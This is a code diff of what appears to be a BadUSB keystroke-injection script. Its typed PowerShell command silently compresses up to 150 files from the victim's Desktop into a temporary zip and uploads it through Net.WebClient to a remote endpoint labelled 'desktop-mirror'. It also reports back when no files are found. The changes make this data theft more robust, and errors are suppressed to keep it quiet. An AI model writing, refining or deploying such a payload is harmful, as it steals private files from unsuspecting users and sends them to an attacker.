@@ -15,8 +15,10 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dsk.zip';Get-Chil
-STRING dItem
-STRING  "$env:USERPROFILE\Desktop" -Recurse -Force -EA 0|Where Length -lt 30MB|Compress-Archive -Dest
-STRING  $z -Force;if(Test-Path $z){UD $z 'desktop-mirror'}"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dsk.zip';$a=@();G
+STRING et-ChildItem
+STRING  -LiteralPath ($env:USERPROFILE+'\Desktop') -Force -File -EA 0|Where {$_.Length -lt 30MB -and
+STRING  $_.Name -notlike '~*'}|Select-Object -First 150|ForEach-Object{$a+=$_.FullName};if($a.Count
+STRING  -gt 0){Compress-Archive -LiteralPath $a -Dest $z -Force;UD $z 'desktop-mirror'}else{'Tiada
+STRING  fail'|Out-File ($env:TEMP+'\_n.txt');UD ($env:TEMP+'\_n.txt') 'desktop-mirror-none'}"
 ENTER
